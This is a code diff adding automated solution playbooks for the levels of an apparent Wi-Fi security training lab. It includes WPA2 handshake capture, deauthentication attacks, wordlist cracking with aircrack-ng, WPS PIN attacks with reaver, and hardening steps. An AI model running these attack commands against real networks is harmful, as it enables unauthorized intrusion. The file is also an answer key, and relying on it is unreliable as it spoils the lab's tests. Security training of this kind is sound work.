@@ -475,6 +475,125 @@ const PLAY = {
     ],
     ['labcheck', FLAG],
   ],
+  'wifi-survey': [
+    ['cat scope.txt', 'nmcli dev wifi list', (o) => 'answer ' + o.match(/Tayri-Office/g).length],
+    ['nmcli dev wifi list', find(/(\S+) +\d+ +\d+ +\S+ *WEP/)],
+    ['sudo airmon-ng start wlan0'],
+    [
+      'sudo airodump-ng wlan0mon',
+      (o, m) =>
+        find(
+          new RegExp(
+            `${o.match(/(\S+) .*<length/)?.[1] ?? o.match(/(\S+) .*Tayri-(?:Vault|Boardroom|Payroll|Archive)/)[1]} +\\S+ +-\\d+ +(\\S+)`,
+          ),
+        )(o),
+    ],
+    ['sudo airmon-ng stop wlan0mon', 'nmcli dev wifi connect Tayri-Setup'],
+    ['ip addr', says(/192\.168\.88\./), 'curl http://192.168.88.1/', FLAG],
+  ],
+  'wifi-handshake': [
+    ['sudo airmon-ng start wlan0', 'sudo airodump-ng wlan0mon', find(/(\d+) +WPA2 .*Tayri-Studio/)],
+    [
+      (o, m) => bg(`sudo airodump-ng -c ${m._ch} --bssid ${m._bssid} -w studio wlan0mon`),
+      'WAIT',
+      (o, m) => `sudo aireplay-ng --deauth 5 -a ${m._bssid} wlan0mon`,
+      'WAIT',
+    ],
+    ['aircrack-ng -w /usr/share/wordlists/common.txt studio-01.cap', find(/KEY FOUND! \[ (\S+) \]/)],
+    ['sudo airmon-ng stop wlan0mon', (o, m) => `nmcli dev wifi connect Tayri-Studio password ${m._pass}`],
+    ['nmap 192.168.50.0/24', (o) => `curl http://${o.match(/(192\.168\.50\.[2-9]\d)/)[1]}:8080/`, FLAG],
+  ],
+  'wifi-wps': [
+    ['sudo airmon-ng start wlan0', 'sudo wash -i wlan0mon', find(/No +(Tayri-\S+)/)],
+    ['answer 11000'],
+    [(o) => `sudo reaver -i wlan0mon -b ${o.all.match(/(\S+) .*No +Tayri-Annex/)[1]}`, find(/WPA PSK: '(.+?)'/)],
+    [
+      'sudo airmon-ng stop wlan0mon',
+      (o, m) => `nmcli dev wifi connect Tayri-Annex password ${m._pass}`,
+      'cat handover.txt',
+      (o) => pw('ssh admin@192.168.60.1', o.match(/password {3}(\S+)/)[1]),
+    ],
+    [
+      "sudo sed -i 's/wps_state=2/wps_state=0/' /etc/hostapd/annex.conf",
+      "sudo sed -i 's/wpa_passphrase=.*/wpa_passphrase=seven slow green boats/' /etc/hostapd/annex.conf",
+      'sudo systemctl restart hostapd',
+    ],
+    ['labcheck', FLAG],
+  ],
+  'wifi-twin': [
+    [
+      'cat access-points.csv',
+      'grep Tayri-Office sensors/*.csv',
+      (o) =>
+        'answer ' + [...o.matchAll(/csv:([^,]+)/g)].map((m) => m[1]).find((b) => !o.split('sensors/')[0].includes(b)),
+    ],
+    [(o, m) => `grep ${m._twin} sensors/*.csv`, find(/,(open),/)],
+    [(o, m) => `grep ${m._twin} sensors/*.csv`, find(/sensors\/(\w+)\.csv:.*-(?:2|3)\d\n/)],
+    [(o, m) => `grep ${m._twin} joins.log`, find(/lap-(\w+)/)],
+    [
+      'ssh ops@fleet01',
+      "sudo sed -i 's/security=any/security=wpa/' /etc/fleet/wifi.conf",
+      'sudo systemctl restart fleet',
+      (o, m) => pw(`sudo passwd ${m._who}`, 'Copper-otter-512', 'Copper-otter-512'),
+    ],
+    ['labcheck', FLAG],
+  ],
+  'wifi-harden': [
+    ['cat devices.csv', find(/(scan-\d+),.*WPA2\n/)],
+    [
+      'ssh ops@ap01',
+      "sudo sed -i 's/^wpa=3/wpa=2/;s/^wpa_key_mgmt=.*/wpa_key_mgmt=SAE WPA-PSK/;s/^rsn_pairwise=.*/rsn_pairwise=CCMP/;s/^ieee80211w=0/ieee80211w=1/' /etc/hostapd/office.conf",
+      'sudo systemctl restart hostapd',
+    ],
+    [
+      "sudo sed -i 's/wpa_passphrase=.*/wpa_passphrase=seven-slow-green-boats/' /etc/hostapd/office.conf",
+      "sudo sed -i 's/wps_state=2/wps_state=0/' /etc/hostapd/office.conf",
+      'sudo systemctl restart hostapd',
+    ],
+    [
+      "sudo sed -i 's/br-office/br-guest/' /etc/hostapd/guest.conf",
+      "sudo sed -i 's/ap_isolate=0/ap_isolate=1/' /etc/hostapd/guest.conf",
+      'sudo systemctl restart hostapd',
+    ],
+    ['labcheck', FLAG],
+  ],
+  'wifi-jam': [
+    [
+      'tail -5 /var/log/syslog',
+      'cat access-points.csv',
+      (o) => 'answer ' + o.match(new RegExp(`(ap0\\d),${o.match(/name of (\S+)/)[1]}`))[1],
+    ],
+    [
+      ...['ap01', 'ap02'].flatMap((h) => [
+        `ssh ops@${h}`,
+        "sudo sed -i 's/ieee80211w=0/ieee80211w=2/' /etc/hostapd/office.conf",
+        'sudo systemctl restart hostapd',
+        'exit',
+      ]),
+    ],
+    [
+      'cat devices.csv',
+      'ssh ops@ap01',
+      'sudo hostapd_cli all_sta',
+      'exit',
+      'ssh ops@ap02',
+      'sudo hostapd_cli all_sta',
+      'exit',
+      (o) => 'answer ' + [...o.matchAll(/(\S+) {2}signal/g)].map((m) => m[1]).find((b) => !o.includes(`,${b}`)),
+    ],
+    [
+      ...['ap01', 'ap02'].flatMap((h) => [
+        `ssh ops@${h}`,
+        "sudo sed -i 's/wpa_passphrase=.*/wpa_passphrase=seven-slow-green-boats/' /etc/hostapd/office.conf",
+        'sudo systemctl restart hostapd',
+        'exit',
+      ]),
+      'ssh ops@fleet01',
+      "sudo sed -i 's/^passphrase=.*/passphrase=seven-slow-green-boats/' /etc/fleet/wifi.conf",
+      'sudo systemctl restart fleet',
+    ],
+    ['labcheck', FLAG],
+  ],
   'ph-inbox': [
     [
       'cat contacts.txt',
